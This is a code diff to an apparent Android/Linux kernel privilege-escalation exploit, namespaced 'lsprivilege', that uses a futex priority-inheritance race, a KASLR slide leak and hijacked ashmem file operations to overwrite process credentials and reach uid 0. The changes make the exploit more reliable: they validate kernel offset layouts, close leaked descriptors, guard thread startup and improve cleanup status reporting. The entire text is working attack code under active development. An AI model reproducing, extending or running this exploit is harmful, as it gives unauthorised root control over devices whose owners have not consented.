@@ -14,6 +14,8 @@ namespace lsprivilege::session {
 
 namespace lsprivilege::route::sigreturn_stack {
     namespace {
+        constexpr size_t kOverlayBytes = 0x200;
+
         bool layout_complete(const profile::SigreturnLayout &layout) noexcept {
             return layout.waiter_shift.has_value() && layout.waiter_off.has_value() &&
                    layout.probe_low.has_value() && layout.probe_high.has_value() &&
@@ -38,6 +40,67 @@ namespace lsprivilege::route::sigreturn_stack {
                    layout.ashmem_release_off.has_value() &&
                    layout.noop_llseek_off.has_value() &&
                    layout.generic_splice_read_off.has_value();
+        }
+
+        bool layout_equal(const profile::SigreturnLayout &a,
+                          const profile::SigreturnLayout &b) noexcept {
+            return a.waiter_shift == b.waiter_shift &&
+                   a.waiter_off == b.waiter_off &&
+                   a.rt_sigreturn_off == b.rt_sigreturn_off &&
+                   a.probe_low == b.probe_low &&
+                   a.probe_high == b.probe_high &&
+                   a.holder_get_fd_set_off == b.holder_get_fd_set_off &&
+                   a.holder_core_select_off == b.holder_core_select_off &&
+                   a.holder_do_select_off == b.holder_do_select_off &&
+                   a.ashmem_misc_fops == b.ashmem_misc_fops &&
+                   a.ashmem_fops == b.ashmem_fops &&
+                   a.cred_uid_off == b.cred_uid_off &&
+                   a.cred_securebits_off == b.cred_securebits_off &&
+                   a.cred_caps_off == b.cred_caps_off &&
+                   a.cred_security_off == b.cred_security_off &&
+                   a.caps_slots == b.caps_slots &&
+                   a.futex_wake_off == b.futex_wake_off &&
+                   a.futex_wake_size == b.futex_wake_size &&
+                   a.kaslr_align == b.kaslr_align &&
+                   a.configfs_read_off == b.configfs_read_off &&
+                   a.configfs_write_off == b.configfs_write_off &&
+                   a.ashmem_ioctl_off == b.ashmem_ioctl_off &&
+                   a.ashmem_compat_ioctl_off == b.ashmem_compat_ioctl_off &&
+                   a.ashmem_mmap_off == b.ashmem_mmap_off &&
+                   a.ashmem_open_off == b.ashmem_open_off &&
+                   a.ashmem_release_off == b.ashmem_release_off &&
+                   a.noop_llseek_off == b.noop_llseek_off &&
+                   a.generic_splice_read_off == b.generic_splice_read_off;
+        }
+
+        bool layout_valid(const profile::SigreturnLayout &layout) noexcept {
+            if (!layout_complete(layout)) return false;
+            if (*layout.waiter_shift < 0 || *layout.waiter_shift >= 64) return false;
+            const int32_t waiter_off = *layout.waiter_off;
+            if (waiter_off < 0 ||
+                static_cast<size_t>(waiter_off) + 0x50 > kOverlayBytes) {
+                return false;
+            }
+            if (*layout.probe_low >= *layout.probe_high) return false;
+            if (*layout.cred_uid_off > 0x1000 ||
+                *layout.cred_securebits_off > 0x1000 ||
+                *layout.cred_caps_off > 0x1000 ||
+                (layout.cred_security_off && *layout.cred_security_off > 0x1000)) {
+                return false;
+            }
+            if (*layout.caps_slots < 1 || *layout.caps_slots > 5) return false;
+            if (*layout.futex_wake_size == 0 || *layout.futex_wake_size > 0x1000) return false;
+            const uint64_t align = *layout.kaslr_align;
+            if (align < 0x1000 || (align & (align - 1)) != 0) return false;
+            return *layout.rt_sigreturn_off != 0 && *layout.holder_get_fd_set_off != 0 &&
+                   *layout.holder_core_select_off != 0 &&
+                   *layout.holder_do_select_off != 0 && *layout.ashmem_misc_fops != 0 &&
+                   *layout.ashmem_fops != 0 && *layout.futex_wake_off != 0 &&
+                   *layout.configfs_read_off != 0 && *layout.configfs_write_off != 0 &&
+                   *layout.ashmem_ioctl_off != 0 && *layout.ashmem_compat_ioctl_off != 0 &&
+                   *layout.ashmem_mmap_off != 0 && *layout.ashmem_open_off != 0 &&
+                   *layout.ashmem_release_off != 0 && *layout.noop_llseek_off != 0 &&
+                   *layout.generic_splice_read_off != 0;
         }
     } // namespace
 
@@ -64,7 +127,7 @@ namespace lsprivilege::route::sigreturn_stack {
 
 #if !defined(__ANDROID__)
     int32_t SigreturnStackRoute::prepare() noexcept {
-        if (!layout_complete(layout)) return fail(30, EINVAL);
+        if (!layout_valid(layout)) return fail(30, EINVAL);
         status.code = ROUTE_RETRYABLE;
         return 0;
     }
@@ -143,7 +206,6 @@ namespace lsprivilege::route::sigreturn_stack {
         constexpr int32_t kSigreturnAttempts = 8;
         constexpr uint32_t kFakeWaiterPrio = 130;
         constexpr uint32_t kFpsimdMagic = 0x46508001U;
-        constexpr size_t kOverlayBytes = 0x200;
         constexpr uint64_t kSpinMax = 2000000000ULL;
 
 #ifndef ASHMEM_NAME_LEN
@@ -186,6 +248,7 @@ namespace lsprivilege::route::sigreturn_stack {
         struct ChannelState final {
             std::atomic<int32_t> holder_started{0};
             std::atomic<uintptr_t> holder_table{0};
+            std::atomic<bool> layout_published{false};
             uintptr_t slide = 0;
             uintptr_t image_base = 0;
             profile::SigreturnLayout layout{};
@@ -231,11 +294,6 @@ namespace lsprivilege::route::sigreturn_stack {
         void fdset_put_word(fd_set *set, int32_t word, uint64_t value) {
             auto *bits = reinterpret_cast<unsigned long *>(set);
             bits[word] = static_cast<unsigned long>(value);
-        }
-
-        uint64_t fdset_get_word(const fd_set *set, int32_t word) {
-            const auto *bits = reinterpret_cast<const unsigned long *>(set);
-            return bits[word];
         }
 
         struct HolderFds final {
@@ -449,7 +507,11 @@ namespace lsprivilege::route::sigreturn_stack {
             const int32_t wr = fcntl(raw[1], F_DUPFD, kHolderNfds + 257);
             close(raw[0]);
             close(raw[1]);
-            if (rd < 0 || wr < 0) return nullptr;
+            if (rd < 0 || wr < 0) {
+                if (rd >= 0) close(rd);
+                if (wr >= 0) close(wr);
+                return nullptr;
+            }
             state().holder_block_fd = rd;
             HolderFds sets{};
             build_holder_sets(&sets);
@@ -457,6 +519,8 @@ namespace lsprivilege::route::sigreturn_stack {
             const uintptr_t sf = holder_perf_leak();
             if (!sf) {
                 pr_error("sigreturn holder could not locate select stack\n");
+                close(rd);
+                close(wr);
                 return nullptr;
             }
             state().holder_table.store(sf);
@@ -468,9 +532,12 @@ namespace lsprivilege::route::sigreturn_stack {
 
         bool start_holder() {
             if (state().holder_table.load()) return true;
+            if (state().holder_started.exchange(1)) return false;
             pthread_t thread{};
-            if (pthread_create(&thread, nullptr, holder_thread, nullptr) != 0)
+            if (pthread_create(&thread, nullptr, holder_thread, nullptr) != 0) {
+                state().holder_started.store(0);
                 return false;
+            }
             pthread_detach(thread);
             for (int32_t i = 0; i < 60000 && !state().holder_table.load(); i++) {
                 usleep(1000);
@@ -693,13 +760,14 @@ namespace lsprivilege::route::sigreturn_stack {
         bool acquire_channel(uintptr_t misc_fops, uintptr_t real_fops) {
             int32_t fd = -1;
             for (int32_t attempt = 0; attempt < kAcquireCandidates; attempt++) {
+                if (state().candidate_count >=
+                    static_cast<int32_t>(state().candidates.size())) {
+                    break;
+                }
                 const int32_t candidate = open_ashmem_device();
                 if (candidate < 0) break;
-                if (state().candidate_count <
-                    static_cast<int32_t>(state().candidates.size())) {
-                    state().candidates[static_cast<size_t>(state().candidate_count++)] =
-                            candidate;
-                }
+                state().candidates[static_cast<size_t>(state().candidate_count++)] =
+                        candidate;
                 uint64_t got = 0;
                 const bool read_ok = read_u64(candidate, misc_fops, &got);
                 if (!read_ok || got != state().holder_table.load()) {
@@ -744,6 +812,7 @@ namespace lsprivilege::route::sigreturn_stack {
                 const bool armed = arm_and_walk(
                     race, base, state().holder_table.load(), misc, attempt);
                 calls = race->consumer_calls.load();
+                successes = race->consumer_success.load();
                 if (!armed) break;
                 if (calls > 0 && successes > 0) break;
             }
@@ -817,9 +886,10 @@ namespace lsprivilege::route::sigreturn_stack {
                     }
                 }
                 uint32_t uid = 1;
-                if (!configfs_read_once(fd, cred + *state().layout.cred_uid_off, &uid,
-                                        sizeof(uid)) ||
-                    uid != 0) {
+                const ssize_t uid_read =
+                        configfs_read_once(fd, cred + *state().layout.cred_uid_off, &uid,
+                                           sizeof(uid));
+                if (uid_read != static_cast<ssize_t>(sizeof(uid)) || uid != 0) {
                     return false;
                 }
                 return true;
@@ -827,17 +897,25 @@ namespace lsprivilege::route::sigreturn_stack {
             return false;
         }
 
-        void store_runtime_state(const profile::TargetProfile &profile,
+        bool store_runtime_state(const profile::TargetProfile &profile,
                                  const profile::SigreturnLayout &layout) {
+            if (state().layout_published.load(std::memory_order_acquire)) {
+                return layout_equal(state().layout, layout);
+            }
             state().layout = layout;
             state().image_base =
                     profile.image_text_base(kernel::KIMAGE_TEXT_BASE) + state().slide;
+            state().layout_published.store(true, std::memory_order_release);
+            return true;
         }
     } // namespace
 
     int32_t SigreturnStackRoute::prepare() noexcept {
-        if (!layout_complete(layout)) return fail(30, EINVAL);
-        state().layout = layout;
+        if (!layout_valid(layout)) return fail(30, EINVAL);
+        if (state().layout_published.load(std::memory_order_acquire) &&
+            !layout_equal(state().layout, layout)) {
+            return fail(31, EINVAL);
+        }
         status.code = ROUTE_RETRYABLE;
         return 0;
     }
@@ -878,12 +956,18 @@ namespace lsprivilege::route::sigreturn_stack {
     }
 
     void SigreturnStackRoute::destroy() noexcept {
+        bool restored = true;
         for (size_t fd = 0; fd < stdio_backup.size(); fd++) {
-            if (stdio_backup[fd].valid())
-                dup2(stdio_backup[fd].get(), static_cast<int32_t>(fd));
+            if (stdio_backup[fd].valid() &&
+                dup2(stdio_backup[fd].get(), static_cast<int32_t>(fd)) < 0) {
+                restored = false;
+            }
         }
-        status.userspace_clean = 1;
-        if (status.code != ROUTE_OK && status.kernel_disarmed) {
+        status.userspace_clean = restored ? 1 : 0;
+        if (!restored) {
+            status.code = ROUTE_DIRTY_FAILURE;
+            status.error_number = errno;
+        } else if (status.code != ROUTE_OK && status.kernel_disarmed) {
             status.code = ROUTE_FALLBACK_SAFE;
         }
     }
@@ -942,9 +1026,12 @@ namespace lsprivilege::route::sigreturn_stack {
     /* ---- Middleware policy hooks (Android execution units) ---- */
     bool sigreturn_prepare(session::ExploitSession &session) {
         const profile::SigreturnLayout layout = session.profile.sigreturn_layout();
-        if (!layout_complete(layout)) {
-            pr_error("sigreturn layout incomplete\n");
+        if (!layout_valid(layout)) {
+            pr_error("sigreturn layout invalid\n");
             return false;
+        }
+        if (state().layout_published.load(std::memory_order_acquire)) {
+            return layout_equal(state().layout, layout);
         }
         const sigreturn::SlideLeakConfig config{
             .image_text_base = static_cast<uintptr_t>(
@@ -959,7 +1046,7 @@ namespace lsprivilege::route::sigreturn_stack {
             return false;
         }
         state().slide = *slide;
-        store_runtime_state(session.profile, layout);
+        if (!store_runtime_state(session.profile, layout)) return false;
         pr_success("sigreturn slide=%016zx text_base=%016zx\n",
                    static_cast<size_t>(state().slide),
                    static_cast<size_t>(state().image_base));
@@ -1028,7 +1115,7 @@ namespace lsprivilege::route {
         /* Local race lifecycle: the sigreturn module starts the same
          * owner/consumer workers but owns the trigger and join order, so the
          * generic run_main_route_threads stays byte-identical. */
-        void reset_sigreturn_race(race::PiRace &race, const profile::TargetProfile &profile) {
+        void reset_sigreturn_race(race::PiRace &race) {
             race.wait_futex = 0;
             race.target_futex = 0;
             race.chain_futex = 0;
@@ -1080,7 +1167,7 @@ namespace lsprivilege::route {
     Status sigreturn_attack_write(session::ExploitSession &exploit_session,
                                   const memory::WriteRequest &request) {
         race::PiRace &race = exploit_session.race;
-        reset_sigreturn_race(race, exploit_session.profile);
+        reset_sigreturn_race(race);
         race.request = &request;
         int32_t error = race.consumer_owner.start(race::consumer_thread, &race);
         if (error == 0) error = race.owner_owner.start(race::owner_thread, &race);
@@ -1095,7 +1182,7 @@ namespace lsprivilege::route {
             if (race.consumer_owner.joinable()) (void) race.consumer_owner.join();
             return false;
         }
-        const RouteStatus status = trigger_sigreturn_race(race, exploit_session.profile);
+        RouteStatus status = trigger_sigreturn_race(race, exploit_session.profile);
         race.consumer_stop.store(1);
         race.owner_stop.store(1);
         const int32_t waiter_error =
@@ -1108,6 +1195,10 @@ namespace lsprivilege::route {
                 waiter_error ? waiter_error : (owner_error ? owner_error : consumer_error);
         if (join_error != 0) {
             pr_warning("sigreturn PI worker join errno=%d\n", join_error);
+            status.code = ROUTE_DIRTY_FAILURE;
+            status.error_number = join_error;
+            status.kernel_disarmed = 0;
+            return false;
         }
         return status.code == ROUTE_OK;
     }
